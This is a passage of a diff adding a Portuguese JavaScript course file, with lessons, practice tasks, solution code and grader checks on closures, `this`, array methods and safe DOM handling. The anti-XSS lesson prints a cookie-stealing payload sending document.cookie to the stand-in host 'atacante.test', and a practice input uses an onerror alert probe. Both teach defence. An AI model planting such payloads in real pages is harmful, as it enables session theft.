+            "solutionCode": "const modulos = [\"Fundamentos\", \"Funções\"];\nconst trilhaBase = { nome: \"JavaScript\", autor: \"Hubschool\", ativo: true };\n\nconst { nome, carga = 20, ...detalhes } = trilhaBase;\nconst novosModulos = [...modulos, \"DOM Seguro\"];\nconst trilhaAtualizada = { ...trilhaBase, carga, modulos: novosModulos };\n\nfunction listarComPrefixo(prefixo, ...itens) {\n  return itens.map((item, idx) => `${prefixo} ${idx + 1}: ${item}`);\n}\n\nconst linhas = listarComPrefixo(\"Módulo\", ...trilhaAtualizada.modulos);\nconsole.log(`Trilha: ${nome} (${carga}h) | Autor: ${detalhes.autor}`);\nconsole.log(`Original: ${modulos.length} | Atualizada: ${trilhaAtualizada.modulos.length}`);\nconsole.log(linhas.join(\" ; \"));\n\nconst ul = document.querySelector(\"#modulos-lista\");\nif (ul) {\n  for (const linha of linhas) {\n    const li = document.createElement(\"li\");\n    li.textContent = linha;\n    ul.appendChild(li);\n  }\n}\n",
+            "expectedConsoleOutput": [
+              "Trilha: JavaScript (20h) | Autor: Hubschool",
+              "Original: 2 | Atualizada: 3",
+              "Módulo 1: Fundamentos ; Módulo 2: Funções ; Módulo 3: DOM Seguro"
+            ],
+            "checks": [
+              {
+                "id": "js-m1-03-c1",
+                "description": "Usa destructuring com valor padrão carga = 20 e rest",
+                "type": "code-regex",
+                "target": "const\\s*\\{\\s*nome,\\s*carga\\s*=\\s*20,\\s*\\.\\.\\.detalhes\\s*\\}"
+              },
+              {
+                "id": "js-m1-03-c2",
+                "description": "Usa spread [...modulos, ...] mantendo modulos original intacto",
+                "type": "code-includes",
+                "target": "[...modulos"
+              },
+              {
+                "id": "js-m1-03-c3",
+                "description": "Preserva array original com 2 itens e atualizado com 3",
+                "type": "output-includes",
+                "target": "Original: 2 | Atualizada: 3"
+              },
+              {
+                "id": "js-m1-03-c4",
+                "description": "Renderiza os <li> dentro de #modulos-lista",
+                "type": "dom-selector",
+                "target": "#modulos-lista li"
+              }
+            ]
+          }
+        }
+      ]
+    },
+    {
+      "id": "js-m2-funcoes-hof",
+      "title": "Módulo 2: Funções, Escopo, Closures, this & HOFs",
+      "level": "intermediario",
+      "description": "Entenda como o escopo léxico cria closures poderosas, domine o binding dinâmico de `this` e transforme dados com `map`, `filter` e `reduce`.",
+      "lessons": [
+        {
+          "id": "js-m2-01-escopo-closures",
+          "title": "Funções, Escopo Léxico e Closures na Prática",
+          "level": "intermediario",
+          "estimatedMinutes": 20,
+          "objectives": [
+            "Explicar o que é escopo léxico e como a cadeia de escopos (*scope chain*) resolve variáveis.",
+            "Construir *closures* para encapsular estado privado sem expor variáveis globais.",
+            "Aplicar closures em fábricas de funções (*factory functions*) e memoização."
+          ],
+          "contentMarkdown": "# Escopo Léxico e Closures\n\nEm JavaScript, o escopo é **léxico** (estático): onde uma função é **definida** no código-fonte determina a quais variáveis externas ela terá acesso, e não onde ela é chamada.\n\n## O que é uma Closure?\n\nUma **closure** acontece quando uma função interna continua lembrando e acessando variáveis do escopo de sua função externa, mesmo depois que a função externa já terminou de executar e saiu da Call Stack.\n\n```js\nfunction criarContador(inicial = 0) {\n  let total = inicial; // estado privado na closure\n  return {\n    incrementar(passo = 1) {\n      total += passo;\n      return total;\n    },\n    valorAtual() {\n      return total;\n    }\n  };\n}\n\nconst c = criarContador(10);\nc.incrementar(5); // 15\n// Não é possível alterar `total` diretamente por fora!\n```\n\n## Casos de Uso Reais\n\n1. **Encapsulamento de estado privado** sem precisar de classes complexas.\n2. **Fábricas de validadores / formatadores** pré-configurados (ex.: `criarFormatadorMoeda(\"BRL\")`).\n3. **Debounce, throttle e cache/memoização** preservando timers ou mapas entre chamadas.",
+          "keyTakeaways": [
+            "Escopo léxico é determinado pela posição da declaração no código-fonte.",
+            "Closures capturam referências às variáveis externas (não apenas uma foto estática).",
+            "Closures permitem encapsular estado privado e criar funções especializadas."
+          ],
+          "practice": {
+            "mode": "web-js",
+            "title": "Fábrica de Cofre com Estado Privado via Closure",
+            "instructions": "Crie `criarCarteira(saldoInicial)` retornando `{ depositar(valor), sacar(valor), saldo() }` usando uma variável interna privada na closure. `sacar` só deve descontar se `valor > 0 && valor <= saldoAtual` (retornando `true` ou `false`). Teste depósitos, saque válido e tentativa de saque maior que o saldo.",
+            "files": {
+              "filename": "app.js",
+              "html": "<div class=\"wallet\">\n  <h3>Carteira Digital</h3>\n  <p id=\"saldo-view\">Saldo: R$ 0</p>\n</div>",
+              "css": ".wallet { font-family: system-ui, sans-serif; padding: 14px; border: 1px solid #cbd5e1; border-radius: 8px; }",
+              "code": "function criarCarteira(saldoInicial = 0) {\n  // TODO: guarde saldoAtual aqui (closure) e retorne depositar, sacar, saldo\n}\n\nconst carteira = criarCarteira(100);\nconsole.log(\"Complete a carteira\");\n"
+            },
+            "solutionCode": "function criarCarteira(saldoInicial = 0) {\n  let saldoAtual = saldoInicial;\n  return {\n    depositar(valor) {\n      if (valor > 0) saldoAtual += valor;\n      return saldoAtual;\n    },\n    sacar(valor) {\n      if (valor <= 0 || valor > saldoAtual) return false;\n      saldoAtual -= valor;\n      return true;\n    },\n    saldo() {\n      return saldoAtual;\n    }\n  };\n}\n\nconst carteira = criarCarteira(100);\ncarteira.depositar(50);\nconst ok1 = carteira.sacar(30);\nconst ok2 = carteira.sacar(500);\n\nconsole.log(`Saque 30: ${ok1} | Saque 500: ${ok2}`);\nconsole.log(`Saldo final: ${carteira.saldo()} | Propriedade exposta: ${carteira.saldoAtual}`);\n\nconst view = document.querySelector(\"#saldo-view\");\nif (view) {\n  view.textContent = `Saldo: R$ ${carteira.saldo()}`;\n}\n",
+            "expectedConsoleOutput": [
+              "Saque 30: true | Saque 500: false",
+              "Saldo final: 120 | Propriedade exposta: undefined"
+            ],
+            "checks": [
+              {
+                "id": "js-m2-01-c1",
+                "description": "Declara estado privado let dentro de criarCarteira",
+                "type": "code-regex",
+                "target": "function\\s+criarCarteira[\\s\\S]*let\\s+saldoAtual"
+              },
+              {
+                "id": "js-m2-01-c2",
+                "description": "Bloqueia saque acima do saldo retornando false",
+                "type": "output-includes",
+                "target": "Saque 30: true | Saque 500: false"
+              },
+              {
+                "id": "js-m2-01-c3",
+                "description": "Mantém saldoAtual inacessível diretamente fora da closure",
+                "type": "output-includes",
+                "target": "Saldo final: 120 | Propriedade exposta: undefined"
+              }
+            ]
+          }
+        },
+        {
+          "id": "js-m2-02-this-arrow-bind",
+          "title": "Contexto this, Arrow Functions e bind",
+          "level": "intermediario",
+          "estimatedMinutes": 20,
+          "objectives": [
+            "Entender que em funções tradicionais `this` depende de **como** a função é chamada (call-site).",
+            "Diferenciar o `this` dinâmico de funções tradicionais do `this` léxico das *arrow functions*.",
+            "Fixar contexto explicitamente usando `.bind()`, `.call()` ou wrapper arrow function."
+          ],
+          "contentMarkdown": "# Contexto `this`, Arrow Functions e `bind`\n\nDiferente de linguagens baseadas em classes estáticas, em JavaScript o valor de `this` em uma **função tradicional** é decidido no momento da chamada (*call-site*):\n\n1. **Chamada como método (`obj.fn()`)**: `this` aponta para `obj`.\n2. **Chamada solta (`const f = obj.fn; f()`)**: em *strict mode* (padrão de módulos e classes), `this` é `undefined`.\n3. **Explicitamente com `bind / call / apply`**: você fixa quem será `this`.\n\n## Arrow Functions não têm `this` próprio\n\nUma *arrow function* (`() => {}`) **herda o `this` léxico** do escopo onde foi criada. Por isso:\n- É excelente para callbacks dentro de métodos (ex.: dentro de `map`, `setTimeout`).\n- **Não** deve ser usada como método de objeto quando você precisa que `this` seja o próprio objeto.\n\n```js\nconst cronometro = {\n  segundos: 0,\n  iniciar() {\n    // Arrow function herda o `this` de iniciar() -> cronometro\n    return () => {\n      this.segundos += 1;\n      return this.segundos;\n    };\n  }\n};\n```",
+          "keyTakeaways": [
+            "Em funções tradicionais, `this` é dinâmico e definido na invocação.",
+            "Arrow functions capturam o `this` léxico do escopo pai e não sofrem alteração com `.bind()`.",
+            "Use `.bind(obj)` ou arrow wrapper ao passar métodos de objeto como callbacks."
+          ],
+          "practice": {
+            "mode": "web-js",
+            "title": "Corrigindo o Contexto this em Callbacks",
+            "instructions": "O objeto `jogador` possui `nome` e `pontos`, além do método `ganharPontos(qtd)`. Crie uma função `executarAcao(callback)` que invoca `callback(25)` de forma isolada. Passe o método preso ao contexto usando `.bind(jogador)` e também crie uma arrow function interna em `criarIncrementador()` que preserva o `this` léxico.",
+            "files": {
+              "filename": "app.js",
+              "html": "<div class=\"score\">\n  <p id=\"placar\">Pontos: 0</p>\n</div>",
+              "css": ".score { font-family: system-ui, sans-serif; padding: 12px; border: 1px solid #cbd5e1; border-radius: 8px; }",
+              "code": "const jogador = {\n  nome: \"Lucas\",\n  pontos: 10,\n  ganharPontos(qtd) {\n    this.pontos += qtd;\n    return `${this.nome}: ${this.pontos}`;\n  }\n};\n\nfunction executarAcao(fn) {\n  return fn(25);\n}\n\n// TODO: chame executarAcao com jogador.ganharPontos vinculado via .bind\n// e adicione método criarIncrementador() usando arrow function\nconsole.log(\"Ajuste o this!\");\n"
+            },
+            "solutionCode": "\"use strict\";\nconst jogador = {\n  nome: \"Lucas\",\n  pontos: 10,\n  ganharPontos(qtd) {\n    this.pontos += qtd;\n    return `${this.nome}: ${this.pontos}`;\n  },\n  criarIncrementador() {\n    return (qtd) => {\n      this.pontos += qtd;\n      return `${this.nome}: ${this.pontos}`;\n    };\n  }\n};\n\nfunction executarAcao(fn) {\n  return fn(25);\n}\n\nconst viaBind = executarAcao(jogador.ganharPontos.bind(jogador));\nconst inc = jogador.criarIncrementador();\nconst viaArrow = inc(15);\n\nconsole.log(`Bind -> ${viaBind}`);\nconsole.log(`Arrow -> ${viaArrow}`);\n\nconst placar = document.querySelector(\"#placar\");\nif (placar) {\n  placar.textContent = viaArrow;\n}\n",
+            "expectedConsoleOutput": [
+              "Bind -> Lucas: 35",
+              "Arrow -> Lucas: 50"
+            ],
+            "checks": [
+              {
+                "id": "js-m2-02-c1",
+                "description": "Usa .bind(jogador) para preservar contexto no callback",
+                "type": "code-includes",
+                "target": ".bind(jogador)"
+              },
+              {
+                "id": "js-m2-02-c2",
+                "description": "Usa arrow function dentro de criarIncrementador",
+                "type": "code-regex",
+                "target": "criarIncrementador\\(\\)\\s*\\{[\\s\\S]*=>"
+              },
+              {
+                "id": "js-m2-02-c3",
+                "description": "Executa corretamente via bind somando 25",
+                "type": "output-includes",
+                "target": "Bind -> Lucas: 35"
+              },
+              {
+                "id": "js-m2-02-c4",
+                "description": "Executa corretamente via arrow function léxica somando 15",
+                "type": "output-includes",
+                "target": "Arrow -> Lucas: 50"
+              }
+            ]
+          }
+        },
+        {
+          "id": "js-m2-03-hof-map-filter-reduce",
+          "title": "Higher-Order Functions com map, filter e reduce",
+          "level": "intermediario",
+          "estimatedMinutes": 22,
+          "objectives": [
+            "Substituir laços imperativos verbosos por pipelines declarativos e imutáveis.",
+            "Combinar `filter` (seleção), `map` (transformação 1-para-1) e `reduce` (agregação).",
+            "Compreender quando usar `some`, `every` e `find`."
+          ],
+          "contentMarkdown": "# Higher-Order Functions: `map`, `filter` e `reduce`\n\nUma **Higher-Order Function (HOF)** recebe funções como argumento ou devolve funções. Nos arrays do JavaScript, os métodos de HOF tornam transformações de dados previsíveis e sem mutação do array original.\n\n## Os 3 Pilares\n\n- **`filter(fn)`**: mantém apenas os itens em que `fn(item)` retorna truthy (tamanho <= original).\n- **`map(fn)`**: transforma cada item em um novo valor (sempre retorna um array do **mesmo tamanho**).\n- **`reduce(fn, valorInicial)`**: reduz o array a um único resultado (número, objeto, string, mapa). **Sempre passe o `valorInicial`!**\n\n```js\nconst pedidos = [\n  { id: 1, pago: true, total: 120 },\n  { id: 2, pago: false, total: 80 },\n  { id: 3, pago: true, total: 200 }\n];\n\nconst faturamento = pedidos\n  .filter((p) => p.pago)\n  .map((p) => p.total)\n  .reduce((acc, valor) => acc + valor, 0); // 320\n```\n\n## Bônus Úteis\n\n- **`find(fn)`**: retorna o primeiro elemento correspondente (ou `undefined`) e para imediatamente.\n- **`some(fn)` / `every(fn)`**: retornam booleano com curto-circuito.",
+          "keyTakeaways": [
+            "`filter`, `map` e `reduce` não alteram o array original.",
+            "Sempre informe o valor inicial em `reduce((acc, item) => ..., inicial)` para evitar erros em arrays vazios.",
+            "Use `find`, `some` e `every` quando quiser interromper a busca assim que a condição for satisfeita."
+          ],
+          "practice": {
+            "mode": "web-js",
+            "title": "Relatório Declarativo de Aulas Concluídas",
+            "instructions": "Dado o array `aulas`, filtre apenas as concluídas (`concluida === true`), use `map` para obter seus títulos em maiúsculas ou minutos, calcule com `reduce` o total de minutos concluídos e encontre a primeira aula pendente usando `find`. Imprima o resumo e renderize os títulos concluídos.",
+            "files": {
+              "filename": "app.js",
+              "html": "<div class=\"report\">\n  <h3>Progresso</h3>\n  <p id=\"total-min\"></p>\n  <ul id=\"concluidas\"></ul>\n</div>",
+              "css": ".report { font-family: system-ui, sans-serif; padding: 14px; border: 1px solid #cbd5e1; border-radius: 8px; }",
+              "code": "const aulas = [\n  { titulo: \"Variáveis\", minutos: 15, concluida: true },\n  { titulo: \"Closures\", minutos: 20, concluida: true },\n  { titulo: \"Event Loop\", minutos: 25, concluida: false }\n];\n\n// TODO: filter + map + reduce + find\nconsole.log(\"Calcule com HOFs\");\n"
+            },
+            "solutionCode": "const aulas = [\n  { titulo: \"Variáveis\", minutos: 15, concluida: true },\n  { titulo: \"Closures\", minutos: 20, concluida: true },\n  { titulo: \"Event Loop\", minutos: 25, concluida: false }\n];\n\nconst concluidas = aulas.filter((a) => a.concluida);\nconst titulos = concluidas.map((a) => a.titulo);\nconst totalMinutos = concluidas.reduce((acc, a) => acc + a.minutos, 0);\nconst proxima = aulas.find((a) => !a.concluida);\n\nconsole.log(`Concluídas: ${titulos.join(\", \")}`);\nconsole.log(`Total minutos: ${totalMinutos}`);\nconsole.log(`Próxima: ${proxima ? proxima.titulo : \"Nenhuma\"}`);\n\nconst totalEl = document.querySelector(\"#total-min\");\nif (totalEl) totalEl.textContent = `Total: ${totalMinutos} min`;\nconst ul = document.querySelector(\"#concluidas\");\nif (ul) {\n  for (const t of titulos) {\n    const li = document.createElement(\"li\");\n    li.textContent = t;\n    ul.appendChild(li);\n  }\n}\n",
+            "expectedConsoleOutput": [
+              "Concluídas: Variáveis, Closures",
+              "Total minutos: 35",
+              "Próxima: Event Loop"
+            ],
+            "checks": [
+              {
+                "id": "js-m2-03-c1",
+                "description": "Usa .filter, .map e .reduce no pipeline",
+                "type": "code-regex",
+                "target": "\\.filter\\([\\s\\S]*\\.map\\([\\s\\S]*\\.reduce\\("
+              },
+              {
+                "id": "js-m2-03-c2",
+                "description": "Usa .find para localizar a próxima aula pendente",
+                "type": "code-includes",
+                "target": ".find("
+              },
+              {
+                "id": "js-m2-03-c3",
+                "description": "Soma 35 minutos das aulas concluídas",
+                "type": "output-includes",
+                "target": "Total minutos: 35"
+              },
+              {
+                "id": "js-m2-03-c4",
+                "description": "Popula #concluidas li no DOM",
+                "type": "dom-selector",
+                "target": "#concluidas li"
+              }
+            ]
+          }
+        }
+      ]
+    },
+    {
+      "id": "js-m3-dom-eventos",
+      "title": "Módulo 3: DOM Seguro, Eventos, Formulários & CSS Dinâmico",
+      "level": "intermediario",
+      "description": "Construa interfaces interativas seguras contra XSS usando `textContent`, delegação de eventos, validação de formulários e manipulação de classes/atributos.",
+      "lessons": [
+        {
+          "id": "js-m3-01-dom-seguro-textcontent",
+          "title": "DOM Seguro: textContent vs innerHTML e Anti-XSS",
+          "level": "intermediario",
+          "estimatedMinutes": 18,
+          "objectives": [
+            "Selecionar elementos com `querySelector` e construir nós com `document.createElement`.",
+            "Explicar por que `innerHTML` abre brecha para Cross-Site Scripting (XSS) com dados dinâmicos.",
+            "Usar `textContent` e `DocumentFragment` para renderização segura e eficiente."
+          ],
+          "contentMarkdown": "# DOM Seguro: `textContent` vs `innerHTML`\n\nO **DOM** (*Document Object Model*) representa sua página HTML como uma árvore de nós manipulável por JavaScript. A forma como você insere conteúdo nessa árvore impacta diretamente a **segurança** da aplicação.\n\n## O Perigo de `innerHTML`\n\n`innerHTML` entrega a string ao parser HTML do navegador. Se um usuário enviar:\n\n```text\n<img src=\"x\" onerror=\"fetch('https://atacante.test/?c='+document.cookie)\">\n```\n\ne você fizer `div.innerHTML = comentario`, o script malicioso será interpretado! Isso se chama **XSS (Cross-Site Scripting)**.\n\n## A Abordagem Segura: `createElement` + `textContent`\n\n- **`textContent`** trata qualquer texto como caracteres literais — tags `<script>` ou `<img>` aparecem como texto inofensivo na tela, nunca como HTML executável.\n- **`document.createElement(\"li\")`** + **`appendChild`** (ou `append`) cria elementos reais mantendo performance e segurança.\n\n```js\nconst li = document.createElement(\"li\");\nli.textContent = entradaSuspeita; // 100% seguro contra XSS\nlista.appendChild(li);\n```",
+          "keyTakeaways": [
+            "Nunca concatene dados de usuários ou APIs externas dentro de `innerHTML`.",
+            "Construa elementos com `document.createElement()` e preencha texto com `textContent`.",
+            "Use `DocumentFragment` ao inserir dezenas de itens de uma vez para minimizar reflows."
+          ],
+          "practice": {
+            "mode": "web-js",
+            "title": "Renderizador de Comentários Imune a XSS",
+            "instructions": "Receba a lista `comentarios` (incluindo uma tentativa de ataque `<img src=x onerror=alert(1)>`). Crie uma função `renderizarSeguro(listaEl, textos)` usando `document.createElement(\"li\")` e `textContent` (NÃO use `innerHTML`), adicionando a classe `comentario-seguro` em cada `<li>`. Verifique no console que nenhum elemento `<img>` foi criado no DOM.",
+            "files": {
+              "filename": "app.js",
+              "html": "<section class=\"feed\">\n  <h3>Comentários</h3>\n  <ul id=\"feed-lista\"></ul>\n</section>",
+              "css": ".feed { font-family: system-ui, sans-serif; padding: 14px; }\n.comentario-seguro { background: #f1f5f9; margin: 6px 0; padding: 8px 10px; border-radius: 6px; list-style: none; }",
+              "code": "const comentarios = [\n  \"Ótima aula sobre DOM!\",\n  \"<img src=x onerror=alert(1)> Texto malicioso\"\n];\n\nconst listaEl = document.querySelector(\"#feed-lista\");\n\nfunction renderizarSeguro(container, textos) {\n  // TODO: criar <li>, aplicar classe 'comentario-seguro' e usar textContent\n}\n\nrenderizarSeguro(listaEl, comentarios);\n"
+            },
+            "solutionCode": "const comentarios = [\n  \"Ótima aula sobre DOM!\",\n  \"<img src=x onerror=alert(1)> Texto malicioso\"\n];\n\nconst listaEl = document.querySelector(\"#feed-lista\");\n\nfunction renderizarSeguro(container, textos) {\n  if (!container) return;\n  const frag = document.createDocumentFragment();\n  for (const texto of textos) {\n    const li = document.createElement(\"li\");\n    li.classList.add(\"comentario-seguro\");\n    li.textContent = texto;\n    frag.appendChild(li);\n  }\n  container.appendChild(frag);\n}\n\nrenderizarSeguro(listaEl, comentarios);\n\nconst qtdImgs = document.querySelectorAll(\"#feed-lista img\").length;\nconst qtdItens = document.querySelectorAll(\"#feed-lista li.comentario-seguro\").length;\nconsole.log(`Itens renderizados: ${qtdItens}`);\nconsole.log(`Tags img injetadas: ${qtdImgs}`);\n",
+            "expectedConsoleOutput": [
+              "Itens renderizados: 2",
+              "Tags img injetadas: 0"
+            ],
+            "checks": [
+              {
+                "id": "js-m3-01-c1",
+                "description": "Usa document.createElement e textContent",
+                "type": "code-regex",
+                "target": "createElement\\([\\s\\S]*textContent"
+              },
+              {
+                "id": "js-m3-01-c2",
+                "description": "Renderiza 2 itens seguros sem injetar tag img",
+                "type": "output-includes",
+                "target": "Tags img injetadas: 0"
+              },
+              {
+                "id": "js-m3-01-c3",
+                "description": "Cria elementos li.comentario-seguro dentro de #feed-lista",
+                "type": "dom-selector",
+                "target": "#feed-lista li.comentario-seguro"
+              }
+            ]
+          }
+        },
+        {
+          "id": "js-m3-02-eventos-formularios",
+          "title": "Event Listeners, Delegação de Eventos e Formulários",
+          "level": "intermediario",
+          "estimatedMinutes": 22,
+          "objectives": [
+            "Interceptar submissão de formulários com `event.preventDefault()` e ler campos com segurança.",
+            "Aplicar **delegação de eventos** usando `event.target.closest(...)`.",
+            "Exibir mensagens de validação acessíveis sem recarregar a página."
+          ],
+          "contentMarkdown": "# Eventos, Formulários e Delegação\n\nInterfaces web reagem a ações do usuário (cliques, digitação, envio de formulários) por meio de **Event Listeners**.\n\n## Formulários sem Reload com `preventDefault()`\n\nPor padrão, o evento `submit` de um `<form>` recarrega a página. Para validar e processar em JavaScript:\n\n```js\nform.addEventListener(\"submit\", (event) => {\n  event.preventDefault();\n  const nome = inputNome.value.trim();\n  if (nome.length < 3) {\n    erroEl.textContent = \"Informe pelo menos 3 caracteres.\";\n    return;\n  }\n  erroEl.textContent = \"\";\n});\n```\n\n## Delegação de Eventos (*Event Delegation*)\n\nQuando eventos disparam em um elemento filho (ex.: um botão dentro de um `<li>`), eles sobem pela árvore DOM (*Event Bubbling*). Em vez de anexar 100 listeners em 100 botões, anexamos **1 listener no elemento pai**:\n\n```js\nlista.addEventListener(\"click\", (event) => {\n  const botao = event.target.closest(\"button[data-acao='remover']\");\n  if (!botao) return;\n  botao.closest(\"li\")?.remove();\n});\n```\n\nIsso economiza memória e funciona automaticamente para itens adicionados dinamicamente depois!",
+          "keyTakeaways": [
+            "Sempre chame `event.preventDefault()` no handler de `submit` quando controlar o envio via JS.",
+            "Use `element.closest(seletor)` dentro de listeners delegados para lidar com cliques em ícones/spans dentro de botões.",
+            "Normalize entradas de formulário com `.trim()` antes de validar comprimento ou formato."
+          ],
+          "practice": {
+            "mode": "web-js",
+            "title": "Formulário de Tarefas com Delegação de Eventos",
+            "instructions": "Conecte um listener `submit` ao `#form-tarefa` usando `event.preventDefault()` para validar que o título tenha ao menos 3 caracteres e adicionar um `<li>` com botão `[data-remover]` em `#tarefas`. Adicione também um listener delegado em `#tarefas` usando `.closest(\"[data-remover]\")`. Ao final, dispare um submit programático de teste (com valor `\"Estudar Eventos\"`) para validar no console e no DOM.",
+            "files": {
+              "filename": "app.js",
+              "html": "<form id=\"form-tarefa\">\n  <input id=\"campo-titulo\" type=\"text\" value=\"Estudar Eventos\" />\n  <button type=\"submit\">Adicionar</button>\n</form>\n<p id=\"feedback\"></p>\n<ul id=\"tarefas\"></ul>",
+              "css": "form { display: flex; gap: 8px; font-family: system-ui, sans-serif; }\n#feedback { color: #dc2626; font-size: 0.9rem; }",
+              "code": "const form = document.querySelector(\"#form-tarefa\");\nconst input = document.querySelector(\"#campo-titulo\");\nconst feedback = document.querySelector(\"#feedback\");\nconst lista = document.querySelector(\"#tarefas\");\n\n// TODO: adicionar listener submit com preventDefault e delegação em lista\nconsole.log(\"Implemente os listeners\");\n"
+            },
+            "solutionCode": "const form = document.querySelector(\"#form-tarefa\");\nconst input = document.querySelector(\"#campo-titulo\");\nconst feedback = document.querySelector(\"#feedback\");\nconst lista = document.querySelector(\"#tarefas\");\n\nfunction adicionarTarefa(titulo) {\n  const limpo = titulo.trim();\n  if (limpo.length < 3) {\n    if (feedback) feedback.textContent = \"Título deve ter pelo menos 3 caracteres.\";\n    return false;\n  }\n  if (feedback) feedback.textContent = \"\";\n  const li = document.createElement(\"li\");\n  li.className = \"tarefa-item\";\n  const span = document.createElement(\"span\");\n  span.textContent = limpo;\n  const btn = document.createElement(\"button\");\n  btn.type = \"button\";\n  btn.textContent = \"Remover\";\n  btn.setAttribute(\"data-remover\", \"true\");\n  li.append(span, \" \", btn);\n  lista?.appendChild(li);\n  return true;\n}\n\nform?.addEventListener(\"submit\", (event) => {\n  event.preventDefault();\n  const ok = adicionarTarefa(input?.value ?? \"\");\n  if (ok && input) input.value = \"\";\n});\n\nlista?.addEventListener(\"click\", (event) => {\n  const alvo = event.target;\n  if (!(alvo instanceof Element)) return;\n  const btn = alvo.closest(\"[data-remover]\");\n  if (!btn) return;\n  btn.closest(\"li\")?.remove();\n});\n\n// Simulação automática no playground para validação imediata\nform?.dispatchEvent(new Event(\"submit\", { cancelable: true }));\nconsole.log(`Tarefas na lista: ${document.querySelectorAll(\"#tarefas li.tarefa-item\").length}`);\n",
+            "expectedConsoleOutput": [
+              "Tarefas na lista: 1"
+            ],
+            "checks": [
+              {
+                "id": "js-m3-02-c1",
+                "description": "Usa addEventListener('submit') com preventDefault()",
+                "type": "code-regex",
+                "target": "addEventListener\\(\\s*[\"']submit[\"'][\\s\\S]*preventDefault\\(\\)"
+              },
+              {
+                "id": "js-m3-02-c2",
+                "description": "Usa delegação de eventos com .closest(",
+                "type": "code-includes",
+                "target": ".closest("
+              },
+              {
+                "id": "js-m3-02-c3",
+                "description": "Adiciona 1 tarefa no DOM via submit",
+                "type": "output-includes",
+                "target": "Tarefas na lista: 1"
+              },
+              {
+                "id": "js-m3-02-c4",
+                "description": "Elemento li.tarefa-item presente em #tarefas",
+                "type": "dom-selector",
+                "target": "#tarefas li.tarefa-item"
+              }
+            ]
+          }
+        },
+        {
+          "id": "js-m3-03-css-dinamico-dataset",
+          "title": "Manipulação de Classes, dataset e CSS Dinâmico",
+          "level": "intermediario",
+          "estimatedMinutes": 18,
+          "objectives": [
+            "Alternar estados visuais de forma limpa usando `element.classList` (`add`, `remove`, `toggle`, `contains`).",
+            "Armazenar metadados semânticos em atributos HTML `data-*` via `element.dataset`.",
+            "Atualizar variáveis CSS customizadas (`style.setProperty`) mantendo estilos desacoplados."
+          ],
+          "contentMarkdown": "# `classList`, `dataset` e CSS Dinâmico\n\nEvite escrever dezenas de linhas com `element.style.backgroundColor = ...`. A melhor prática é definir os estados no CSS e deixar o JavaScript alternar **classes** e **atributos `data-*`**.\n\n## `classList`\n\n- `el.classList.add(\"ativo\")` / `remove(\"ativo\")`\n- `el.classList.toggle(\"ativo\", condicao)`: o segundo argumento booleano garante o estado exato sem inverter acidentalmente!\n- `el.classList.contains(\"ativo\")`: verifica se a classe está aplicada.\n\n## `dataset` (Atributos `data-*`)\n\nNo HTML: `<div id=\"card\" data-status=\"pendente\" data-prioridade=\"alta\">`.\nNo JS, o navegador expõe automaticamente via camelCase em `el.dataset`:\n\n```js\ncard.dataset.status = \"concluido\"; // gera data-status=\"concluido\" no HTML\n```\n\n## CSS Custom Properties via JS\n\nPara temas ou barras de progresso dinâmicas, altere uma variável CSS em vez de várias regras:\n\n```js\nbarra.style.setProperty(\"--progresso\", \"75%\");\n```",
+          "keyTakeaways": [
+            "Prefira alternar classes CSS com `classList` em vez de manipular múltiplos estilos inline.",
+            "`classList.toggle(classe, booleano)` torna atualizações de estado idempotentes.",
+            "`element.dataset` mapeia atributos `data-nome-composto` para `dataset.nomeComposto`."
+          ],
+          "practice": {
+            "mode": "web-js",
+            "title": "Cartão de Status Interativo com classList e dataset",
+            "instructions": "Crie `aplicarProgresso(cardEl, barraEl, percentual)` que define `--progresso` via `style.setProperty`, atualiza `cardEl.dataset.estado` para `\"concluido\"` quando `percentual >= 100` (ou `\"em-andamento\"` caso contrário) e usa `cardEl.classList.toggle(\"card-concluido\", percentual >= 100)`. Execute com `100` e registre no console.",
+            "files": {
+              "filename": "app.js",
+              "html": "<article id=\"card-aula\" class=\"card\" data-estado=\"inicial\">\n  <h3 id=\"card-titulo\">Módulo DOM</h3>\n  <div class=\"trilho\"><div id=\"barra\" class=\"barra\"></div></div>\n</article>",
+              "css": ".card { --progresso: 0%; font-family: system-ui, sans-serif; padding: 14px; border: 2px solid #cbd5e1; border-radius: 10px; }\n.card-concluido { border-color: #16a34a; background: #f0fdf4; }\n.trilho { height: 10px; background: #e2e8f0; border-radius: 999px; overflow: hidden; }\n.barra { height: 100%; width: var(--progresso); background: #2563eb; transition: width 0.2s; }",
+              "code": "const card = document.querySelector(\"#card-aula\");\nconst barra = document.querySelector(\"#barra\");\n\nfunction aplicarProgresso(cardEl, barraEl, percentual) {\n  // TODO: style.setProperty, dataset.estado e classList.toggle\n}\n\nconsole.log(\"Aplique o progresso\");\n"
+            },
+            "solutionCode": "const card = document.querySelector(\"#card-aula\");\nconst barra = document.querySelector(\"#barra\");\n\nfunction aplicarProgresso(cardEl, barraEl, percentual) {\n  if (!cardEl || !barraEl) return;\n  const concluido = percentual >= 100;\n  cardEl.style.setProperty(\"--progresso\", `${percentual}%`);\n  barraEl.style.setProperty(\"--progresso\", `${percentual}%`);\n  cardEl.dataset.estado = concluido ? \"concluido\" : \"em-andamento\";\n  cardEl.classList.toggle(\"card-concluido\", concluido);\n}\n\naplicarProgresso(card, barra, 100);\nconsole.log(`Estado: ${card?.dataset.estado} | Classe concluída: ${card?.classList.contains(\"card-concluido\")}`);\n",
+            "expectedConsoleOutput": [
+              "Estado: concluido | Classe concluída: true"
+            ],
+            "checks": [
+              {
+                "id": "js-m3-03-c1",
+                "description": "Usa classList.toggle e dataset.estado",
+                "type": "code-regex",
+                "target": "classList\\.toggle[\\s\\S]*dataset\\.estado|dataset\\.estado[\\s\\S]*classList\\.toggle"
+              },
+              {
+                "id": "js-m3-03-c2",
+                "description": "Atualiza variável CSS com style.setProperty",
+                "type": "code-includes",
+                "target": "style.setProperty"
+              },
+              {
+                "id": "js-m3-03-c3",
+                "description": "Imprime estado concluido e classe ativa no console",
+                "type": "output-includes",
+                "target": "Estado: concluido | Classe concluída: true"
+              },
+              {
+                "id": "js-m3-03-c4",
+                "description": "Aplica classe .card-concluido e data-estado='concluido' no DOM",
+                "type": "dom-selector",
+                "target": "#card-aula.card-concluido[data-estado=\"concluido\"]"
+              }
+            ]
+          }
+        }
+      ]
+    },
+    {
+      "id": "js-m4-async-modulos",
+      "title": "Módulo 4: Assincronismo, Event Loop, Promises & Módulos",
+      "level": "avancado",
+      "description": "Domine o funcionamento real do Event Loop (Microtasks vs Macrotasks), orquestração com Promises e `async/await` e organização modular de código.",
+      "lessons": [
+        {
+          "id": "js-m4-01-event-loop-microtasks",
+          "title": "Event Loop: Call Stack, Microtasks vs Macrotasks",
